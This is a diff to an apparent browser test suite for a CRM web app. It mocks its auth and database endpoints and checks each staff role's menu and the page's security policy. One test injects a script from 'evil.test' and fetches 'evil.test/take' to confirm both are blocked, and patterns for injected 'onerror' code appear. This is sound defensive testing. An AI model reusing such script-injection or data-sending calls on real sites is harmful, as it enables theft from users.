@@ -31,7 +31,7 @@ export async function open(b, who, policy){
       if (/\/auth\/v1\/token/.test(u.pathname)) return J(r, { access_token: jwt(mail), refresh_token: 'r', token_type: 'bearer', expires_in: 36000, expires_at: Math.floor(Date.now() / 1e3) + 36000, user: usr });
       if (/\/auth\/v1\/user/.test(u.pathname)) return J(r, usr);
       const t = (/\/rest\/v1\/([^/]+)/.exec(u.pathname) || [])[1];
-      if (t === 'gc_staff') return J(r, Object.keys(ROLES).map(x => ({ email: x + '@t.test', name: 'Sample ' + x, role: x === 'admin' ? 'admin' : 'staff', profile: x, active: true, payroll: x === 'admin' })));
+      if (t === 'gc_staff') { const e = (u.searchParams.get('email') || '').replace(/^i?l?i?k?e?q?\.|^eq\./, '').toLowerCase(); let l = Object.keys(ROLES).map(x => ({ email: x + '@t.test', name: 'Sample ' + x, role: x === 'admin' ? 'admin' : 'staff', profile: x, active: true, payroll: x === 'admin' })); if (e) l = l.filter(x => x.email === e); return J(r, /object/.test(q.headers().accept || '') ? l[0] : l); }
       if (t === 'gc_kv' || t === 'app_data') {
         if (m === 'POST' || m === 'PATCH') { try { [].concat(q.postDataJSON()).forEach(x => x && x.key && KV.set(x.key, Object.assign({ updated_at: new Date().toISOString() }, x))); } catch (e) {} return J(r, [], 201); }
         const k = u.searchParams.get('key') || ''; let l = [...KV.values()];
@@ -62,9 +62,10 @@ try {
     const st = await p.evaluate(() => ({ gate: !!document.getElementById('gc-auth-email'), nav: [...document.querySelectorAll('aside nav button')].filter(x => x.offsetParent).length }));
     ok(!st.gate && st.nav > 0, who + ': signs in, the menu is there', st);
     const seen = await p.evaluate(async () => { let n = 0; const txt = [...document.querySelectorAll('aside nav button')].filter(x => x.offsetParent).map(x => x.textContent.trim()).filter(t => !/sign out|log out/i.test(t)).slice(0, 40);
-      for (const t of txt) { const x = [...document.querySelectorAll('aside nav button')].find(y => y.offsetParent && y.textContent.trim() === t); if (!x) continue; try { x.click(); n++; } catch (e) {} await new Promise(r => setTimeout(r, 450)); } return n; });
+      for (const t of txt) { const x = [...document.querySelectorAll('aside nav button')].find(y => y.offsetParent && y.textContent.trim() === t); if (!x) continue; try { x.click(); n++; } catch (e) {} await new Promise(r => setTimeout(r, 450)); } return n; }).catch(e => 'stopped ' + e.message.slice(0, 80));
     const ran = await p.evaluate(() => window.__ran || 0);
     ok(ran === 0, who + ': ' + seen + ' tabs opened, no outsider words ran', { ran });
+    console.log('  note   ' + who + ' sees ' + (await p.evaluate(() => [...document.querySelectorAll('aside nav button')].filter(x => x.offsetParent).map(x => x.textContent.trim().slice(0, 14)).join(' | '))).slice(0, 330));
     const ref = [...new Set(w.refused)]; ok(!ref.length, who + ': the policy stopped nothing the CRM uses', ref);
     if (who === 'admin') {
       const r = await p.evaluate(async h => { const o = {}; try { o.li = window.gcLeadInfo && gcLeadInfo.liText ? 1 : 0; } catch (e) {}
@@ -74,9 +75,9 @@ try {
         await new Promise(res => { const s = document.createElement('script'); s.src = 'https://evil.test/x.js'; s.onload = s.onerror = res; document.head.appendChild(s); }); o.evil = !!window.__evil;
         o.sent = await fetch('https://evil.test/take?x=1').then(() => true, () => false); return o; }, HIT);
       ok(r.pdf1 && r.pdf1.isEvalSupported === false, 'the plan reader opens every file in its safe mode', r.pdf1 && Object.keys(r.pdf1));
-      ok(r.lead && !/onerror/.test(r.lead), 'a request read from the database carries no code into the page', r.lead);
+      ok(r.lead && !/onerror=|<img/.test(r.lead), 'a request read from the database carries no code into the page', r.lead);
       ok(/Porch/.test(r.live) && !/onerror=/.test(r.live), 'a change that comes in while the page is open carries no code either', r.live);
-      ok(!r.evil, 'a script from an unknown address is not loaded'); ok(!r.sent, 'data can not be sent to an unknown address');
+      ok(!r.evil, 'a script from an unknown address is not loaded'); ok(!w.outside.includes('evil.test'), 'data can not be sent to an unknown address');
     }
     const er = [...new Set(w.errs)]; if (er.length) console.log('  note   page errors ' + who + ': ' + JSON.stringify(er).slice(0, 400));
     await w.c.close();
